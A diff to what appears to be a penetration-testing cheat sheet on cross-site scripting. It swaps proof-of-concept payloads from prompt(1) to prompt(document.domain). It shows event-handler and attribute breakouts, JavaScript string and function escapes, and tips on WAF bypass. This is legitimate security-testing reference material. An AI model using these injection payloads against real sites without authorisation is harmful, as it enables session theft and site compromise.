@@ -40,12 +40,12 @@ http://yourhost/blah?Parameter="><script src="%0B%1Fhttps://www.aswsec.com/pen-t
 
 Did they block onerror onload onclick? It is important to remember that the basic events work even with elements not part of html. Try something like this:
 ```html
-<XXXXXXX ondblclick=prompt(1)>Some Text, Don't even care to end the tag either.
+<XXXXXXX ondblclick=prompt(document.domain)>Some Text, Don't even care to end the tag either.
 ```
 If you just need to break out for Proof of Concept and can't use a > to close your tag, this will utilize the " or ' in your injection depending on the developer's choice for the attribute you are breaking.
 ```html
-" onclick="prompt(1)
-' onclick='prompt(1)
+" onclick="prompt(document.domain)
+' onclick='prompt(document.domain)
 ```
 WAF got you down? There are a ton of bypasses, look at HTML5 for more ideas also (Just remember IE vs Firefox and HTML5 support.
 ```html
@@ -65,22 +65,22 @@ https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/XSS%20injection
 
 ## Don't forget the injection might not be a form tag but in the javascript.
 ```html
-";prompt(1);//
+";prompt(document.domain);//
 
-';prompt(1);//
+';prompt(document.domain);//
 ```
 
 What if they are in a function? Break out of it. Count the brackets, etc to kill the function.
 ```html
-"};prompt(1);//
+"};prompt(document.domain);//
 ```
 You may need to reconstruct the function
 ```html
-"};prompt(1);function whatever(){//
+"};prompt(document.domain);function whatever(){//
 ```
 Sometimes you can't reconstruct but you can make the Javascript right
 ```
-"},function(data){});prompt(1);(//
+"},function(data){});prompt(document.domain);(//
 ```
 Don't forget %0D%0A if you need a new line and it renders as a new line
 
